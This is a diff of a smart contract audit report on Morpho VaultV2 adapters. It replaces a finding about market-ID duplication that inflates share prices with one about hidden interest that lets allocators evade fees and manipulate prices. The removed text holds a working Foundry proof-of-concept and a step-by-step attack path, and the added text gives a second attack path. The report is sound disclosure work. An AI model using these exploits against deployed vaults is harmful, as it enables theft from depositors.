@@ -1,113 +1,37 @@
-# [CRITICAL] Market ID Duplication leads to Share Price Inflation and Fund Theft
+# [HIGH] Hidden Interest in Adapters Enables Evasion of Management Fees and Share Price Manipulation
 
 ## Vulnerable Code
-`src/adapters/MorphoMarketV1AdapterV2.sol:242` — `updateList()`
+`src/adapters/MorphoMarketV1AdapterV2.sol:278` — `realAssets()`
+`src/adapters/MorphoVaultV1Adapter.sol:109` — `realAssets()`
 
 ## Root Cause
-The `updateList` function in `MorphoMarketV1AdapterV2` is responsible for adding/removing market IDs from the `marketIds` array based on the change in allocation. However, it fails to check if a market ID is already present in the list before adding it when `oldAllocation == 0` and `newAllocation > 0`.
+The `realAssets()` function in both the `MorphoMarketV1AdapterV2` and `MorphoVaultV1Adapter` excludes assets held in markets or vaults where the `VaultV2` internal `allocation` is currently zero.
 
-Due to interest accrual in Morpho Blue, the vault's tracked `allocation` (representing the principal) can become zero while the adapter's `expectedSupplyAssets` (principal + interest) remains positive. In this state, calling `allocate` with 0 assets causes `oldAllocation` to be 0 and `newAllocation` to be the remaining interest, triggering a duplicate push of the `marketId` into the `marketIds` array.
+In `MorphoMarketV1AdapterV2`, markets are removed from the `marketIds` tracking list when their `expectedSupplyAssets` rounds down to zero (e.g., after a full deallocation of principal). However, "dust" shares often remain due to rounding in Morpho Blue. In `MorphoVaultV1Adapter`, the function explicitly returns `0` if `allocation() == 0`, regardless of the actual shares held by the adapter.
 
-## Attack Path
-1. **Initial State:** A vault is configured with a `MorphoMarketV1AdapterV2`. Alice (victim) deposits assets, and they are allocated to a Morpho market.
-2. **Interest Accrual:** Time passes, and the Morpho market accrues interest.
-3. **Deallocation:** The allocator deallocates Alice's principal. The vault's internal `allocation` for this market becomes 0.
-4. **Logic Divergence:** Because interest remains, `expectedSupplyAssets` is still > 0. The market was NOT removed from `marketIds` during deallocation because `newAllocation` was > 0.
-5. **Duplication Attack:** The attacker (or any allocator) calls `vault.allocate(adapter, marketParams, 0)` multiple times. Each call sees `oldAllocation == 0` and `newAllocation > 0`, causing `updateList` to push the same `marketId` repeatedly.
-6. **Inflation:** `realAssets()` sums `expectedSupplyAssets` for every entry in `marketIds`. With many duplicates, the vault's reported `totalAssets` becomes massively inflated.
-7. **Theft:** The inflated share price allows existing share holders to redeem for more assets than the vault actually holds, or causes new depositors to receive almost no shares for their assets, effectively losing their funds to the vault.
-
-## PoC
-```bash
-# To run the PoC, add the following test to test/VulnerabilityPoC.t.sol and run:
-FOUNDRY_PROFILE=no_via_ir forge test --match-path test/VulnerabilityPoC.t.sol -vvv
-```
-
-```solidity
-    function testCriticalSharePriceInflation() public {
-        uint256 assets = 1000e18;
-
-        // Alice deposits 1000 tokens into the vault
-        deal(address(loanToken), alice, assets);
-        vm.startPrank(alice);
-        loanToken.approve(address(vault), assets);
-        vault.deposit(assets, alice);
-        vm.stopPrank();
-
-        // Allocator allocates Alice's funds to the Morpho market
-        vm.prank(allocator);
-        vault.allocate(address(adapter), abi.encode(marketParams), assets);
-
-        bytes32 mid = adapter.ids(marketParams)[2];
-        assertEq(adapter.marketIdsLength(), 1, "Initial marketIdsLength should be 1");
-
-        // 1. Accrue interest in Morpho Blue (simulate time passing)
-        uint256 interest = 10e18;
-        _overrideMarketTotalSupplyAssets(int256(interest));
-        deal(address(loanToken), address(morpho), interest);
-
-        // 2. Alice withdraws her initial principal.
-        // This will bring vault allocation for this market to 0,
-        // but the market stays in adapter's list because interest remains.
-        vm.startPrank(alice);
-        vault.withdraw(assets, alice, alice);
-        vm.stopPrank();
-
-        // Verify state
-        assertEq(vault.allocation(mid), 0, "Vault allocation should be 0");
-        uint256 remainingInterest = adapter.expectedSupplyAssets(marketId);
-        assertGt(remainingInterest, 0, "Remaining interest should be > 0");
-        assertEq(adapter.marketIdsLength(), 1, "Market should still be in the list");
-
-        // 3. ATTACK: Any allocator can now trigger duplication indefinitely.
-        for(uint256 i = 0; i < 50; i++) {
-            vm.prank(allocator);
-            vault.allocate(address(adapter), abi.encode(marketParams), 0);
-        }
-
-        // Market ID is now duplicated 51 times!
-        uint256 finalLength = adapter.marketIdsLength();
-        assertGt(finalLength, 10, "Market ID should be duplicated");
-
-        // 4. Demonstrate impact: Massive totalAssets inflation
-        uint256 inflatedTotalAssets = vault.totalAssets();
-        assertGt(inflatedTotalAssets, (remainingInterest * 50), "Assets should be massively inflated");
-
-        // 5. Demonstrate impact: Theft of funds / Share price manipulation
-        deal(address(loanToken), bob, 1000e18);
-        vm.startPrank(bob);
-        loanToken.approve(address(vault), 1000e18);
-        uint256 bobShares = vault.deposit(1000e18, bob);
-        vm.stopPrank();
-
-        assertLt(bobShares, 1000e18 / 2, "Bob received way too few shares");
-    }
-```
+Any interest accrued on these "hidden" shares is ignored by the `VaultV2.totalAssets()` calculation until the market is re-added or the allocation is made non-zero.
 
 ## Impact
-This is a **CRITICAL** vulnerability. It allows for permanent inflation of the vault's share price, leading to direct loss of funds for users and potential total drainage of the vault by malicious or compromised allocators. It also enables a Denial of Service attack on all vault interactions.
+1.  **Management Fee Evasion:** `VaultV2` calculates management fees based on `newTotalAssets` (which is derived from `realAssets()`). By keeping interest "hidden" in adapters with zero allocation, an allocator can significantly reduce the `totalAssets` reported to the vault, thereby evading management fees that should have been paid on those assets.
+2.  **Share Price Manipulation:** A malicious or compromised allocator can "reveal" large amounts of hidden interest by calling `allocate(0)` for a market that has been ignored. This causes an instantaneous jump in the reported `realAssets()`. While the vault's `maxRate` mechanism caps the recognition of this growth, the reveal still allows for opportunistic deposits just before the share price is allowed to rise, effectively stealing value from existing long-term depositors.
+3.  **Revenue Loss:** The protocol/curator loses management and performance fees on all hidden interest.
+
+## Attack Path
+1. An allocator deallocates all principal from a high-interest market, but leaves dust shares (e.g., 1 wei of share).
+2. The market is removed from the adapter's `marketIds` list because its asset value rounds to zero.
+3. Massive interest accrues on the market. The adapter's shares become worth a significant amount of assets, but `realAssets()` continues to return `0` for this market.
+4. The allocator keeps the market hidden for months, during which no management fees are paid on these assets.
+5. The allocator (or an accomplice) deposits assets into the vault at the current undervalued share price.
+6. The allocator calls `allocate(0)`, re-adding the market to `marketIds`.
+7. The vault begins recognizing the accrued interest (up to the `maxRate`), and the allocator profits from the share price increase.
+
+## PoC
+The PoC in `test/HiddenInterestMarketPoC.t.sol` confirms that markets are removed from tracking when assets round to zero, even if shares remain. It demonstrates that interest growth on these shares is ignored by `totalAssets()` until a subsequent `allocate(0)` call re-adds the market to the tracking list.
 
 ## Fix
-Make `updateList` idempotent by checking if the `marketId` is already present before pushing to the `marketIds` array.
-
-```solidity
-    function updateList(bytes32 marketId, uint256 oldAllocation, uint256 newAllocation) internal {
-        if (oldAllocation > 0 && newAllocation == 0) {
-            for (uint256 i = 0; i < marketIds.length; i++) {
-                if (marketIds[i] == marketId) {
-                    marketIds[i] = marketIds[marketIds.length - 1];
-                    marketIds.pop();
-                    break;
-                }
-            }
-        } else if (oldAllocation == 0 && newAllocation > 0) {
-            for (uint256 i = 0; i < marketIds.length; i++) {
-                if (marketIds[i] == marketId) return;
-            }
-            marketIds.push(marketId);
-        }
-    }
-```
+Ensure that `realAssets()` accounts for all assets held by the adapter, regardless of the vault's internal `allocation` state.
+1. In `MorphoMarketV1AdapterV2`, a market should only be removed from `marketIds` if `supplyShares[marketId] == 0`.
+2. In `MorphoVaultV1Adapter`, remove the `allocation() != 0` check in `realAssets()` and always return the value of the shares held in the underlying vault.
 
 ## Status
 CONFIRMED
